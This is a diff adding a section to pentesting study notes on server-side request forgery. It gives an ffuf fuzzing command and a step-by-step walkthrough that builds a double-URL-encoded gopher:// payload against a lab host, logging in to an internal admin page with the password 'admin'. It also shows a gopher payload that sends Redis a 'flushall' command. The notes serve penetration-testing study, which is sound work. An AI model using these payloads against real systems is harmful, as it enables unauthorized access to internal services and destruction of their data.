@@ -72,6 +72,122 @@ Based off [HackTricks](https://hacktricks.wiki/en/pentesting-web/ssrf-server-sid
 | **Open redirect chaining** | SSRF -> trusted redirect to internal host | Very common when direct requests to internal IPs are blocked. |
 | **Header abuse** | `Referer: http://127.0.0.1:8080/` | Used for blind SSRF in analytics/tracking features. |
 
+## FUzzing the directories 
+```bash
+ffuf -w /usr/share/wordlists/SecLists/Discovery/Web-Content/raft-small-words.txt -u http://172.17.0.2/index.php -X POST -H "Content-Type: application/x-www-form-urlencoded" -d "dateserver=http://dateserver.htb/FUZZ.php&date=2024-01-01" -fr "Server at dateserver.htb Port 80"
+```
+## Gopher usage
+
+`http://` only lets you speak HTTP. If the backend fetcher also understands `gopher://`, you can send **arbitrary raw bytes to any TCP port** — a full HTTP request, a Redis command, a SMTP conversation, etc. The gopher URL format is:
+
+```text
+gopher://<host>:<port>/_<payload>
+```
+
+* The `_` right after the port is the gopher "item type" placeholder. It is required, and it is **not** part of your data.
+* Everything **after** `_` is the payload that gets sent to the target, once the URL is decoded.
+
+In this lab we want the internal web server to receive a normal HTTP POST that tries the weak password `admin` on the login form.
+
+### Step 1 - Write the raw request you want the server to send
+
+This is exactly what you would type in Burp Repeater if you could reach `dateserver.htb` directly:
+
+```http
+POST /admin.php HTTP/1.1
+Host: dateserver.htb
+Content-Length: 13
+Content-Type: application/x-www-form-urlencoded
+
+adminpw=admin
+```
+
+### Step 2 - URL-encode that payload once (build the gopher URL)
+
+A URL cannot contain raw spaces or line breaks, so every character that would break the URL structure has to be percent-encoded. The important ones:
+
+| Raw character | Encoded as | Why |
+| :-- | :-- | :-- |
+| space | `%20` | Would split the request line into separate tokens |
+| newline (CR + LF) | `%0D%0A` | Header/body separators — this is what makes it a *multi-line* HTTP request |
+| `=` (in `adminpw=admin`) | `%3D` | Delimiter inside the body |
+| `/` (in `HTTP/1.1`) | `%2F` | Path separator, safe to encode |
+| `#`, `?`, `%` | `%23`, `%3F`, `%25` | The URL parser would otherwise treat them as fragment/query/escape |
+
+Everything else (`POST`, `Host:`, `Content-Length:`, the path `/admin.php`, …) can stay literal. So the transformation looks like this — **original on top, encoded below**:
+
+```text
+ORIGINAL                                          ENCODED
+----------------------------------------------------------------------------------------------
+POST /admin.php HTTP/1.1                          POST%20/admin.php%20HTTP%2F1.1
+Host: dateserver.htb                              Host:%20dateserver.htb
+Content-Length: 13                                Content-Length:%2013
+Content-Type: application/x-www-form-urlencoded   Content-Type:%20application/x-www-form-urlencoded
+<blank line>                                      %0D%0A
+adminpw=admin                                     adminpw%3Dadmin
+```
+
+Now wrap it with the scheme, host, port and the `_` separator:
+
+```text
+gopher://dateserver.htb:80/_POST%20/admin.php%20HTTP%2F1.1%0D%0AHost:%20dateserver.htb%0D%0AContent-Length:%2013%0D%0AContent-Type:%20application/x-www-form-urlencoded%0D%0A%0D%0Aadminpw%3Dadmin
+```
+
+If this URL were given straight to the fetcher, it would work: the app would decode it, push those bytes at `dateserver.htb:80`, and the internal server would answer the login attempt.
+
+### Step 3 - URL-encode the whole gopher URL a second time
+
+Here is the catch: we are not handing the URL over directly. It travels **inside a POST parameter** (`dateserver=...`), and the web framework URL-decodes that parameter **once** before the value ever reaches the fetcher.
+
+So the decoding happens twice on the way in:
+
+```text
+what you send  ->  framework decodes once  ->  fetcher reads the value  ->  fetcher decodes the gopher payload
+```
+
+If we only encoded once, the framework's decode would eat our encoding and hand a broken/malformed URL to the fetcher. To survive that first decode, we encode the **entire gopher URL** one more time. The rule is simple: every `%` becomes `%25`.
+
+```text
+AFTER STEP 2 (gopher URL)                                        AFTER STEP 3 (encoded again)
+-----------------------------------------------------------------------------------------------------
+gopher://dateserver.htb:80/_POST%20/admin.php...adminpw%3Dadmin   gopher%3a//dateserver.htb%3a80/_POST%2520/admin.php...adminpw%253Dadmin
+```
+
+Notice the pattern:
+
+* `:` → `%3a`
+* `%20` → `%2520`  (the `%` turned into `%25`)
+* `%3D` → `%253D`
+* `%0D%0A` → `%250D%250A`
+
+`//` and the `/` of `/admin.php` are left as-is — they are legal in a URL path, so they do not need encoding.
+
+### Step 4 - Send the final request
+
+```http
+POST /index.php HTTP/1.1
+Host: 172.17.0.2
+Content-Length: 265
+Content-Type: application/x-www-form-urlencoded
+
+dateserver=gopher%3a//dateserver.htb%3a80/_POST%2520/admin.php%2520HTTP%252F1.1%250D%250AHost%3a%2520dateserver.htb%250D%250AContent-Length%3a%252013%250D%250AContent-Type%3a%2520application/x-www-form-urlencoded%250D%250A%250D%250Aadminpw%253Dadmin&date=2024-01-01
+```
+
+What happens on the server:
+
+1. The framework decodes `dateserver` **once** → it now holds the Step 2 gopher URL.
+2. The fetcher reads that URL, decodes the payload **again** → it recovers the original raw POST request.
+3. The bytes are pushed to `dateserver.htb:80`, which treats them as a real HTTP request and replies.
+
+### Practical notes
+
+* **Double encoding is the usual gotcha.** Whenever your SSRF payload itself sits inside a URL-encoded parameter (query string or POST body), count the decode layers and encode once per layer. Getting a `Malformed URL` error almost always means you are one layer short.
+* **CRLF (`%0D%0A`) is the whole trick.** It is what lets you smuggle a second request line, headers and a body through a single URL — without it gopher would only send one line.
+* **Works far beyond HTTP.** The same technique builds payloads for internal services, e.g. Redis:
+  `gopher://127.0.0.1:6379/_*1%0d%0a$8%0d%0aflushall%0d%0a` — still one gopher URL, still encoded per layer.
+* **Not every backend supports it.** Many modern HTTP libraries have dropped `gopher://`, so this usually only works against older or custom fetchers. Always test it — legacy and internal services are common — but expect `http://`, `file://` and redirects to be your primary paths.
+* Only test what is in scope.
+
 ## PortSwigger SSRF Labs 
 
 ### Lab 1 : Basic SSRF Against the local server 
